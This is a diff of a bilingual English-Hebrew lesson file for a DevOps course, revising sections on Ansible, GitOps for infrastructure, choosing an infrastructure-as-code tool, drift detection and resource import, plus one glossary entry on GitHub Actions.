-        en: `<p><strong>Provisioning</strong> creates cloud resources (VPCs, clusters, databases, IAM). <strong>Configuration management</strong> configures what runs inside an existing machine (packages, files, users, services). <strong>Ansible</strong> is agentless (SSH/WinRM), push-based, with idempotent modules:</p>
+        en: `<p>That's a different job. <strong>Provisioning</strong> creates cloud resources: VPCs, clusters, databases, IAM. <strong>Configuration management</strong> sets up what runs inside an existing machine: packages, files, users, services. The common tool for the second is <strong>Ansible</strong>. It needs no agent, because it connects over SSH or WinRM and pushes the changes, and its modules are idempotent: they change only what isn't right yet. Look at how the second task and the handler are connected:</p>
 <pre>- hosts: db_servers
   become: true
   tasks:
@@ -984,14 +1096,16 @@ spec:
     - name: restart chrony
       ansible.builtin.service: { name: chronyd, state: restarted }
 # ansible-playbook -i inventory/prod site.yml --check --diff   (dry run)</pre>
-<p>Ansible <em>can</em> create cloud resources, but it has no state and no plan, so deletions and drift are on you — use Terraform/OpenTofu for that. Chef and Puppet are agent-based, pull-based alternatives, now mostly in legacy fleets. In a world of containers and <strong>immutable images</strong> (Packer-built AMIs, cloud-init, Kubernetes), most config management moved into the image build; Ansible remains strong for VMs, network devices, on-prem and day-2 operations.</p>
-<p><strong>GitOps for infrastructure</strong> means the main branch is the desired state and every change is a PR with a plan attached:</p>
+<p><code>notify</code> restarts chrony only if the file really changed. The last line is a dry run, which shows the differences without touching anything.</p>
+<p>Ansible <em>can</em> create cloud resources too, but it has no state and no plan. If you delete a task, the resource stays, and nobody tells you. For that, use Terraform or OpenTofu. Chef and Puppet are alternatives with an agent that pulls, found today mostly in older fleets. With containers and <strong>immutable images</strong> (AMIs built by Packer, cloud-init, Kubernetes), most of this work moved into the image build. Ansible is still strong for VMs, network devices, on-prem and day-2 operations.</p>
+<p>Whatever tool you choose, someone has to run it, and it shouldn't be a laptop. <strong>GitOps for infrastructure</strong> means that the main branch is the desired state, and every change is a PR with a plan attached. There are three parts:</p>
 <ul>
-<li><strong>PR automation</strong>: Atlantis (self-hosted; comments <code>tofu plan</code> output on the PR, <code>atlantis apply</code> after approval), HCP Terraform, Spacelift, env0, Terrateam, Digger.</li>
-<li><strong>Pull-based</strong>: Flux's tofu-controller reconciles Terraform/OpenTofu from git; Crossplane + Argo CD makes infra just more Kubernetes manifests.</li>
-<li><strong>Policy as code</strong> on the plan: OPA/Conftest, Checkov, Trivy, or Sentinel — block public buckets, untagged resources, or a plan that destroys a database.</li>
-</ul>`,
-        he: `<p><strong>Provisioning</strong> יוצר משאבי ענן (VPCs, clusters, מסדי נתונים, IAM). <strong>Configuration management</strong> מגדיר מה רץ בתוך מכונה קיימת (packages, קבצים, משתמשים, services). <strong>Ansible</strong> הוא agentless (SSH/WinRM), עובד ב-push, עם modules שהם idempotent:</p>
+<li><strong>PR automation:</strong> Atlantis (self-hosted) writes the output of <code>tofu plan</code> as a comment on the PR, and runs <code>atlantis apply</code> after the approval. HCP Terraform, Spacelift, env0, Terrateam and OpenTaco (formerly Digger) do similar work.</li>
+<li><strong>Pull-based:</strong> Flux's tofu-controller reconciles Terraform/OpenTofu from git. With Crossplane and Argo CD, infrastructure is just more Kubernetes manifests.</li>
+<li><strong>Policy as code</strong> on the plan: OPA/Conftest, Checkov, Trivy or Sentinel can block a public bucket, a resource without tags, or a plan that destroys a database.</li>
+</ul>
+<p>Now all the names from the board have a place. It's time to choose.</p>`,
+        he: `<p>זאת עבודה אחרת. <strong>Provisioning</strong> יוצר משאבי ענן: VPCs, clusters, מסדי נתונים ו-IAM. <strong>Configuration management</strong> מגדיר מה רץ בתוך מכונה קיימת: packages, קבצים, משתמשים ו-services. הכלי הנפוץ לשני הוא <strong>Ansible</strong>. הוא לא צריך agent, כי הוא מתחבר ב-SSH או ב-WinRM ודוחף את השינויים, וה-modules שלו idempotent: הם משנים רק את מה שעוד לא נכון. ראה איך ה-task השני וה-handler קשורים:</p>
 <pre>- hosts: db_servers
   become: true
   tasks:
@@ -1004,19 +1118,22 @@ spec:
     - name: restart chrony
       ansible.builtin.service: { name: chronyd, state: restarted }
 # ansible-playbook -i inventory/prod site.yml --check --diff   (dry run)</pre>
-<p>Ansible <em>יכול</em> ליצור משאבי ענן, אבל אין לו state ואין לו plan, אז מחיקות ו-drift עליך — לזה משתמשים ב-Terraform/OpenTofu. Chef ו-Puppet הם חלופות מבוססות agent שעובדות ב-pull, והיום נמצאות בעיקר בצי מכונות ותיק. בעולם של containers ו-<strong>immutable images</strong> (AMIs שנבנו עם Packer, cloud-init, Kubernetes), רוב ה-configuration management עבר לשלב בניית ה-image; Ansible נשאר חזק ל-VMs, לרכיבי רשת, ל-on-prem ולתפעול day-2.</p>
-<p><strong>GitOps לתשתית</strong> אומר שה-branch הראשי הוא ה-desired state וכל שינוי הוא PR עם plan מצורף:</p>
+<p><code>notify</code> מפעיל מחדש את chrony רק אם הקובץ באמת השתנה. השורה האחרונה היא dry run, שמראה את ההבדלים בלי לגעת בכלום.</p>
+<p>Ansible <em>יכול</em> גם ליצור משאבי ענן, אבל אין לו state ואין לו plan. אם מוחקים task, המשאב נשאר, ואף אחד לא מספר לך. בשביל זה השתמש ב-Terraform או ב-OpenTofu. Chef ו-Puppet הם חלופות עם agent שמושך, והיום הן נמצאות בעיקר בצי מכונות ותיק. עם containers ו-<strong>immutable images</strong> (AMIs שנבנו עם Packer, cloud-init, Kubernetes), רוב העבודה הזאת עברה לשלב בניית ה-image. Ansible עדיין חזק ל-VMs, לרכיבי רשת, ל-on-prem ולתפעול day-2.</p>
+<p>בכל כלי שתבחר, מישהו צריך להריץ אותו, וזה לא צריך להיות לפטופ. <strong>GitOps לתשתית</strong> אומר שה-branch הראשי הוא ה-desired state, וכל שינוי הוא PR עם plan מצורף. יש לזה שלושה חלקים:</p>
 <ul>
-<li><strong>אוטומציה של PR</strong>: Atlantis (self-hosted; מגיב על ה-PR עם הפלט של <code>tofu plan</code>, ו-<code>atlantis apply</code> אחרי אישור), HCP Terraform, Spacelift, env0, Terrateam, Digger.</li>
-<li><strong>מבוסס pull</strong>: ה-tofu-controller של Flux עושה reconcile ל-Terraform/OpenTofu מ-git; Crossplane ביחד עם Argo CD הופכים את התשתית לעוד manifests של Kubernetes.</li>
-<li><strong>Policy as code</strong> על ה-plan: OPA/Conftest, Checkov, Trivy או Sentinel — חוסמים buckets ציבוריים, משאבים בלי tags, או plan שמוחק מסד נתונים.</li>
-</ul>`
+<li><strong>אוטומציה של PR:</strong> הכלי Atlantis (self-hosted) כותב את הפלט של <code>tofu plan</code> כתגובה על ה-PR, ומריץ <code>atlantis apply</code> אחרי האישור. עבודה דומה עושים HCP Terraform, Spacelift, env0, Terrateam ו-OpenTaco (לשעבר Digger).</li>
+<li><strong>מבוסס pull:</strong> ה-tofu-controller של Flux עושה reconcile ל-Terraform או OpenTofu מתוך git. עם Crossplane ו-Argo CD, התשתית היא פשוט עוד manifests של Kubernetes.</li>
+<li><strong>Policy as code</strong> על ה-plan: כלים כמו OPA/Conftest, Checkov, Trivy או Sentinel יכולים לחסום bucket ציבורי, משאב בלי tags, או plan שמוחק מסד נתונים.</li>
+</ul>
+<p>עכשיו לכל השמות מהלוח יש מקום. הגיע הזמן לבחור.</p>`
       }
     },
     {
-      h: { en: "Choosing per team, and drift & import strategy", he: "לבחור לפי צוות, ואסטרטגיית drift ו-import" },
+      h: { en: "Choosing one, and adopting what already exists", he: "לבחור כלי, ולאמץ את מה שכבר קיים" },
       body: {
-        en: `<table>
+        en: `<p>Start from the team, not from the tool. Find the row that describes yours:</p>
+<table>
 <tr><th>Situation</th><th>Reasonable default</th></tr>
 <tr><td>Multi-cloud or SaaS providers (Datadog, Cloudflare, GitHub) in the same repo</td><td>Terraform or OpenTofu</td></tr>
 <tr><td>Developers own their infra, strong TS/Python culture, want tests</td><td>Pulumi</td></tr>
@@ -1025,20 +1142,22 @@ spec:
 <tr><td>Platform team offering self-service infra APIs on Kubernetes</td><td>Crossplane (often fronting Terraform-managed foundations)</td></tr>
 <tr><td>Configuring VMs, network gear, on-prem</td><td>Ansible alongside a provisioning tool</td></tr>
 </table>
-<p>Mixing is normal: Terraform for landing zone and networking, Crossplane or Pulumi for app-level resources. What hurts is two tools managing the <em>same</em> resource.</p>
-<p><strong>Drift strategy</strong>: run a scheduled plan per stack (nightly) and alert on changes:</p>
+<p>Mixing is normal: Terraform for the landing zone and the network, Crossplane or Pulumi for resources of the apps. What hurts is two tools that manage the <em>same</em> resource, because each one "fixes" the other's work.</p>
+<p>After the choice, reality keeps moving. <strong>Drift</strong> is a difference between the code and what really exists, usually from a quick fix in the console. Run a plan every night for each stack, and let the exit code tell you:</p>
 <pre>tofu plan -refresh-only -detailed-exitcode -lock=false
 # exit 0 = no drift, 1 = error, 2 = drift detected -&gt; open a ticket / Slack alert</pre>
-<p>Then decide per finding: <strong>revert</strong> (re-apply code), <strong>adopt</strong> (update code to match an intentional console fix), or <strong>ignore</strong> deliberately (<code>lifecycle { ignore_changes = [desired_count] }</code> for an autoscaled field). Reduce new drift by removing console write access in prod (read-only roles + break-glass).</p>
-<p><strong>Import strategy</strong> for ClickOps estates: import blocks plus generated config (Terraform ≥1.5, OpenTofu), one bounded area at a time, until <code>plan</code> shows no changes:</p>
+<p>Then decide about each finding. <strong>Revert</strong> it by applying the code again, <strong>adopt</strong> it by updating the code to match an intentional fix, or <strong>ignore</strong> it on purpose (<code>lifecycle { ignore_changes = [desired_count] }</code> for a field that autoscaling changes). To get less drift in the first place, remove write access to the console in prod, and leave read-only roles plus a break-glass path.</p>
+<p>And the account that was built by hand? <strong>Import</strong> it, one bounded area at a time, until <code>plan</code> shows no changes. An import block (Terraform ≥1.5, OpenTofu) connects an existing resource to a name in the code, and the command in the last line writes the first version of that code:</p>
 <pre>import {
   to = aws_s3_bucket.logs
   id = "acme-prod-logs"
 }
 # tofu plan -generate-config-out=generated.tf   -&gt; review, clean up, commit</pre>
-<p>Bulk helpers: <code>aztfexport</code> (Azure, official), Former2 or Terraformer-style exporters for AWS/GCP, and <code>pulumi import</code> / <code>pulumi convert --from terraform</code> for Pulumi. Generated code is a starting point: rename resources, extract variables and modules before it becomes the thing everyone copies.</p>
-<blockquote>⚠️ Production tip: the riskiest moment in an import is the first <code>apply</code>. Require a plan with zero changes (or only tag additions) before merging an import PR — a "harmless" in-place update on an imported RDS instance can trigger a reboot.</blockquote>`,
-        he: `<table>
+<p>For large amounts there are helpers: <code>aztfexport</code> (Azure, official), Former2 for AWS, and <code>pulumi import</code> or <code>pulumi convert --from terraform</code> for Pulumi. Terraformer, which many guides still recommend, was archived in 2026. Generated code is only a start. Rename the resources and extract variables and modules, before it becomes the thing everyone copies.</p>
+<blockquote>⚠️ Production tip: the riskiest moment of an import is the first <code>apply</code>. Require a plan with zero changes (or only added tags) before you merge an import PR. A "harmless" in-place update on an imported RDS instance can trigger a reboot.</blockquote>
+<p>Back to the meeting. Instead of voting on seven names, ask who will write the code, who holds the state, and who keeps reality in line. The answers usually leave one or two rows of the table. To go deeper, read <a href="#/lesson/cloud-iac">Infrastructure as Code and Terraform</a>, and then <a href="#/lesson/staff-terraform-at-scale">Terraform at Scale</a>.</p>`,
+        he: `<p>מתחילים מהצוות, לא מהכלי. מצא את השורה שמתארת את שלך:</p>
+<table>
 <tr><th>מצב</th><th>ברירת מחדל סבירה</th></tr>
 <tr><td>Multi-cloud או providers של SaaS (Datadog, Cloudflare, GitHub) באותו repo</td><td>Terraform או OpenTofu</td></tr>
 <tr><td>המפתחים אחראים לתשתית שלהם, תרבות חזקה של TS/Python, רוצים טסטים</td><td>Pulumi</td></tr>
@@ -1047,19 +1166,20 @@ spec:
 <tr><td>צוות platform שמציע APIs של self-service לתשתית על Kubernetes</td><td>Crossplane (הרבה פעמים מעל יסודות שמנוהלים ב-Terraform)</td></tr>
 <tr><td>הגדרת VMs, רכיבי רשת, on-prem</td><td>Ansible לצד כלי provisioning</td></tr>
 </table>
-<p>שילוב בין כלים זה נורמלי: Terraform ל-landing zone ולרשת, Crossplane או Pulumi למשאבים ברמת האפליקציה. מה שכואב זה שני כלים שמנהלים את <em>אותו</em> משאב.</p>
-<p><strong>אסטרטגיית drift</strong>: מריצים plan מתוזמן לכל stack (כל לילה) ומתריעים על שינויים:</p>
+<p>שילוב הוא דבר רגיל: Terraform ל-landing zone ולרשת, ו-Crossplane או Pulumi למשאבים של האפליקציות. מה שכואב זה שני כלים שמנהלים את <em>אותו</em> משאב, כי כל אחד "מתקן" את העבודה של השני.</p>
+<p>אחרי הבחירה, המציאות ממשיכה לזוז. <strong>Drift</strong> הוא הבדל בין הקוד למה שקיים באמת, בדרך כלל בגלל תיקון מהיר ב-console. הרץ plan כל לילה לכל stack, ותן ל-exit code לספר לך:</p>
 <pre>tofu plan -refresh-only -detailed-exitcode -lock=false
 # exit 0 = no drift, 1 = error, 2 = drift detected -&gt; open a ticket / Slack alert</pre>
-<p>ואז מחליטים לכל ממצא: <strong>revert</strong> (להחיל שוב את הקוד), <strong>adopt</strong> (לעדכן את הקוד כך שיתאים לתיקון מכוון שנעשה ב-console), או <strong>ignore</strong> בכוונה (<code>lifecycle { ignore_changes = [desired_count] }</code> לשדה שמנוהל ע"י autoscaling). מצמצמים drift חדש ע"י הסרת הרשאות כתיבה ב-console בפרוד (roles של read-only ועוד break-glass).</p>
-<p><strong>אסטרטגיית import</strong> לסביבות שנבנו ב-ClickOps: import blocks ועוד config שנוצר אוטומטית (Terraform 1.5 ומעלה, OpenTofu), אזור מוגדר אחד בכל פעם, עד ש-<code>plan</code> לא מראה שינויים:</p>
+<p>אחר כך מחליטים על כל ממצא. <strong>Revert</strong>: מחילים שוב את הקוד. <strong>Adopt</strong>: מעדכנים את הקוד כך שיתאים לתיקון מכוון. <strong>Ignore</strong>: מתעלמים בכוונה (<code>lifecycle { ignore_changes = [desired_count] }</code> לשדה ש-autoscaling משנה). כדי שיהיה פחות drift מלכתחילה, הסר הרשאות כתיבה ב-console של פרוד, והשאר roles של read-only ומסלול break-glass.</p>
+<p>ומה עם החשבון שנבנה ביד? עושים לו <strong>import</strong>, אזור מוגדר אחד בכל פעם, עד ש-<code>plan</code> לא מראה שינויים. ה-import block (מגרסה 1.5 של Terraform, וגם ב-OpenTofu) מחבר משאב קיים לשם בקוד, והפקודה בשורה האחרונה כותבת את הגרסה הראשונה של הקוד הזה:</p>
 <pre>import {
   to = aws_s3_bucket.logs
   id = "acme-prod-logs"
 }
 # tofu plan -generate-config-out=generated.tf   -&gt; review, clean up, commit</pre>
-<p>כלים ל-import בכמויות: <code>aztfexport</code> (Azure, רשמי), Former2 או exporters בסגנון Terraformer ל-AWS/GCP, ו-<code>pulumi import</code> או <code>pulumi convert --from terraform</code> ל-Pulumi. קוד שנוצר אוטומטית הוא נקודת התחלה: משנים שמות ל-resources, מוציאים variables ו-modules לפני שהוא הופך למה שכולם מעתיקים.</p>
-<blockquote>⚠️ Production tip: הרגע הכי מסוכן ב-import הוא ה-<code>apply</code> הראשון. תדרוש plan עם אפס שינויים (או רק הוספת tags) לפני merge של PR של import — עדכון in-place "תמים" על RDS instance שעבר import יכול לגרום ל-reboot.</blockquote>`
+<p>לכמויות גדולות יש עוזרים: <code>aztfexport</code> (הכלי הרשמי של Azure), Former2 ל-AWS, ו-<code>pulumi import</code> או <code>pulumi convert --from terraform</code> ל-Pulumi. הכלי Terraformer, שהרבה מדריכים עדיין ממליצים עליו, עבר ל-archive ב-2026. קוד שנוצר אוטומטית הוא רק התחלה. שנה שמות ל-resources והוצא variables ו-modules, לפני שהוא הופך למה שכולם מעתיקים.</p>
+<blockquote>⚠️ טיפ לפרודקשן: הרגע הכי מסוכן ב-import הוא ה-<code>apply</code> הראשון. דרוש plan עם אפס שינויים (או רק הוספת tags) לפני merge של PR כזה. עדכון in-place "תמים" על RDS instance שעבר import יכול לגרום ל-reboot.</blockquote>
+<p>נחזור לפגישה. במקום להצביע על שבעה שמות, שאל מי יכתוב את הקוד, מי מחזיק את ה-state, ומי שומר שהמציאות תתאים. התשובות משאירות בדרך כלל שורה אחת או שתיים בטבלה. כדי להעמיק, קרא על <a href="#/lesson/cloud-iac">Infrastructure as Code ו-Terraform</a>, ואחר כך על <a href="#/lesson/staff-terraform-at-scale">Terraform בקנה מידה</a>.</p>`
       }
     }
   ],
@@ -1142,7 +1262,7 @@ spec:
 
 /* ------------------------------------------------------------------ glossary */
 [
-  ["pull_request_target", "GitHub Actions trigger that runs the base branch's workflow for a PR with repo secrets and a write-capable token; dangerous if it checks out or runs the PR's code.", "Trigger של GitHub Actions שמריץ את ה-workflow מה-branch של ה-base עבור PR, עם ה-secrets של ה-repo ו-token עם הרשאות כתיבה; מסוכן אם הוא עושה checkout לקוד של ה-PR או מריץ אותו.", "cicd-github-actions"],
+  ["pull_request_target", "GitHub Actions trigger that runs the default branch's workflow for a PR with repo secrets and a write-capable token; dangerous if it checks out or runs the PR's code.", "Trigger של GitHub Actions שמריץ עבור PR את ה-workflow מ-branch ברירת המחדל, עם ה-secrets של ה-repo ו-token עם הרשאות כתיבה; מסוכן אם הוא עושה checkout לקוד של ה-PR או מריץ אותו.", "cicd-github-actions"],
   ["GITHUB_TOKEN", "Short-lived token GitHub injects into every workflow job, scoped to the repo; its scopes are set with the permissions: key and it expires when the job ends.", "Token קצר-מועד ש-GitHub מזריק לכל job ב-workflow, מוגבל ל-repo; ההרשאות שלו נקבעות עם המפתח permissions: והוא פג כשה-job מסתיים.", "cicd-github-actions"],
   ["Actions Runner Controller (ARC)", "Kubernetes operator from GitHub that runs ephemeral self-hosted Actions runners as Pods and autoscales them from the job queue.", "Operator של Kubernetes מבית GitHub שמריץ runners מסוג self-hosted ו-ephemeral כ-Pods ועושה להם autoscaling לפי תור ה-jobs.", "cicd-github-actions"],
   ["Trunk-based development", "Branching model where everyone merges small changes into main at least daily, with short-lived branches and feature flags instead of long feature branches.", "מודל branching שבו כולם עושים merge לשינויים קטנים ל-main לפחות פעם ביום, עם branches קצרים ו-feature flags במקום feature branches ארוכים.", "release-engineering"],
